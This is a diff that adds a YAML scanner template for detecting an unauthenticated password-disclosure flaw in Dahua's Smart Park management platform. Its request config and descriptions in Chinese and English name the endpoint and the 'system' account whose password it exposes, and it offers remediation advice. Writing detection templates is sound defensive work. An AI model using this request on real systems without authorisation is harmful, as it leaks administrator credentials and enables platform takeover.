@@ -1,0 +1,87 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0494
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: /admin/user_getUserInfoByUserName.action
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 以 system 用户名请求用户信息接口，验证是否未鉴权返回口令字段
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: status
+    ResponseIndex: -1
+    Target: body
+    Condition: equals
+    Content: "200"
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      password
+      pwd
+      passwd
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-306
+CvssScore: "9.8"
+Fingerprint: Dahua
+Lang:
+  - java
+Tech:
+  - dahua
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 大华智慧园区综合管理平台 user_getUserInfoByUserName 任意密码读取
+    Description: |-
+      大华智慧园区综合管理平台的 /admin/user_getUserInfoByUserName.action 接口未鉴权，
+      指定 userName=system 即可读取内置 system 管理员的用户信息（含 password 字段），
+      拿到口令后即可登录平台后台完全接管。
+      （**口令字段判定**）：未认证 GET ?userName=system 返回 200 且响应含 password/pwd/passwd
+      字段即判定。已知边界：返回体为加密/哈希口令同样判命中（泄露即风险）；部分版本对字段做了脱敏
+      （响应无 password 字段）会漏报；本模版只读，不修改任何账号。
+    Solution: 升级大华智慧园区平台到官方修复版本；/admin/*.action 强制鉴权；命中后立即修改 system 等内置账号口令并审计登录记录。
+    AffectedProducts: 大华智慧园区综合管理平台（ICC/智慧园区）
+  en:
+    Name: Dahua Smart Park user_getUserInfoByUserName Arbitrary Password Read
+    Description: |-
+      The /admin/user_getUserInfoByUserName.action endpoint of the Dahua Smart Park management
+      platform is unauthenticated; specifying userName=system reads the built-in system administrator's user
+      info (including the password field), and with the credential the platform backend is fully taken over.
+      Judgment basis (**password field judgment**): an unauthenticated GET ?userName=system returning 200 with a
+      password/pwd/passwd field confirms it. Known limitations: an encrypted/hashed password still counts (any
+      leak is risk); versions masking the field (no password key) will not match; read-only, no account
+      mutation.
+    Solution: Upgrade the Dahua Smart Park platform to the official fixed version; enforce authentication on /admin/*.action; rotate built-in accounts like system and audit logins after a hit.
+    AffectedProducts: Dahua Smart Park Integrated Management Platform (ICC / Smart Park)
+PocType: yaml
+AddTime: 2026-09-28T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
